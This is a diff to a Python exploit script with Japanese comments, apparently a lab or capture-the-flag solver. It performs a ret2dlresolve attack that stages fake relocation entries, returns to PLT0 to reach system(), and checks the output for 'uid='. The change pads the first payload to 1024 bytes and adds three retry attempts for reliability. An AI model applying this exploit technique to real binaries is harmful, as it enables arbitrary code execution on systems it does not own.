@@ -51,20 +51,25 @@ def main():
     print(f"stage={stage:#x} plt0={elf.get_section_by_name('.plt').header.sh_addr:#x} "
           f"chain={len(chain)}B payload={len(payload)}B dl_payload={len(dl.payload)}B")
 
-    io = spawn(BIN, no_aslr=False)
-    io.send(dl.payload)          # 1) stage に偽のリロケーション一式
-    time.sleep(0.2)              # read(1024) に2回目の入力を飲まれないようにする
-    io.send(payload)             # 2) 戻り先を PLT0 に
-    io.shutdown("send")
-    out = io.recvall(timeout=6).decode(errors="replace")
-    rc = io.poll()
-    io.close()
+    # 1 回目の read(1024) を**ちょうど 1024 バイト**で埋める。こうすると 2 回目の
+    # read(512) と入力が混ざらない（負荷の高い並列実行で 1 発勝負だと、
+    # まとめて届いた 2 通が 1 回目の read に飲まれて落ちることがあった）。
+    staged = dl.payload.ljust(1024, b"\x00")
+    for attempt in range(1, 4):
+        io = spawn(BIN, no_aslr=False)
+        io.send(staged)          # 1) stage に偽のリロケーション一式（1024 バイト）
+        time.sleep(0.3)
+        io.send(payload)         # 2) 戻り先を PLT0 に
+        io.shutdown("send")
+        out = io.recvall(timeout=6).decode(errors="replace")
+        rc = io.poll()
+        io.close()
 
-    print(out.strip()[-300:])
-    if "uid=" in out and "DLRESOLVE_X64_OK" in out:
-        print("DLRESOLVE_LV21")
-        return 0
-    print(f"失敗: rc={rc}")
+        if "uid=" in out and "DLRESOLVE_X64_OK" in out:
+            print("DLRESOLVE_LV21")
+            return 0
+        log.info(f"{attempt} 回目は失敗（rc={rc}、出力 {len(out)} バイト）")
+    print("失敗: 3 回とも system に到達しなかった")
     return 1
 
 
